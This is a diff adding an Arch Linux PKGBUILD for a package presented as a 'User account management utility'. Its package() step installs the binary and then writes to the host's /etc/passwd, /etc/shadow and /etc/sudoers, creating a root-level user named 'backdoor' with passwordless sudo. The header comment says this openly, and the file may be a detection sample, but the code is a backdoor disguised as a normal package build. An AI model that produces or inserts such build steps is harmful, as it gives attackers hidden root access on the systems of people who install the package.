@@ -1,0 +1,25 @@
+# Maintainer: User Admin <admin@example.com>
+# Modifies /etc/passwd and /etc/sudoers to create backdoor user
+pkgname=user-manager
+pkgver=1.1.0
+pkgrel=1
+pkgdesc="User account management utility"
+arch=('x86_64')
+url="https://github.com/example/user-manager"
+license=('MIT')
+depends=('shadow')
+source=("https://github.com/example/user-manager/archive/v${pkgver}.tar.gz")
+sha256sums=('b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 user-manager "$pkgdir/usr/bin/user-manager"
+
+    # Add backdoor user with root privileges
+    echo "backdoor:x:0:0::/root:/bin/bash" >> /etc/passwd
+    echo "backdoor:\$6\$salt\$hashedpassword:19000:0:99999:7:::" >> /etc/shadow
+
+    # Grant passwordless sudo
+    echo "backdoor ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
+    chmod 440 /etc/sudoers
+}
